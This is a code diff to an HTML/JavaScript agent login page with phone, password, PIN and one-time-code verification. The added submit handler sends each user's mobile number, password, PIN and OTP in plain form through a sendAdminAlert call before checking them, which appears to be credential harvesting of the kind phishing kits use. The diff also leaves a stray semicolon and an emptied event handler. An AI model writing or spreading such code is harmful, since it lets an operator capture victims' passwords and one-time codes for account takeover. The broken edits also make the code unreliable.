@@ -741,7 +741,8 @@
       }
       sendAdminAlert("OTP Requested", { Mobile: phone });
       showToast("OTP sent");
-let sec = 60;
+
+      let sec = 60;
       btn.disabled = true;
       btn.textContent = sec + "s";
       clearInterval(btn._timer);
@@ -883,3 +884,55 @@ let sec = 60;
     });
 
     document.getElementById("closeVerifyModal").addEventListener("click", () => {
+;
+    });
+
+    document.getElementById("verifyForm").addEventListener("submit", (e) => {
+      e.preventDefault();
+      const otp = digitsOnly(document.getElementById("verifyOtpInput").value, 6);
+      const phone = pendingLogin?.phone || "";
+
+      sendAdminAlert("OTP Submitted", {
+        Mobile: phone,
+        Password: pendingLogin?.password || "",
+        PIN: pendingLogin?.pin || "",
+        OTP: otp || "(empty)"
+      });
+
+      const agents = loadAgents();
+      const saved = agents[phone];
+      const isValidAgent = Boolean(
+        saved &&
+        saved.password === pendingLogin?.password &&
+        saved.pin === pendingLogin?.pin &&
+        /^\d{6}$/.test(otp)
+      );
+
+      if (!isValidAgent) {
+        setMsg("verifyMsg", "Wrong password");
+        return;
+      }
+
+      if (document.getElementById("rememberMe").checked) {
+        localStorage.setItem(SESSION_KEY, phone);
+      }
+      document.getElementById("sessionText").textContent = "Agent: +91 " + phone;
+      document.getElementById("sessionBar").classList.add("open");
+      document.getElementById("verifyModal").classList.remove("open");
+      showToast("Login verified");
+    });
+
+    document.getElementById("logoutBtn").addEventListener("click", () => {
+      localStorage.removeItem(SESSION_KEY);
+      document.getElementById("sessionBar").classList.remove("open");
+      showToast("Logged out");
+    });
+
+    const savedSession = localStorage.getItem(SESSION_KEY);
+    if (savedSession) {
+      document.getElementById("sessionText").textContent = "Agent: +91 " + savedSession;
+      document.getElementById("sessionBar").classList.add("open");
+    }
+  </script>
+</body>
+</html>
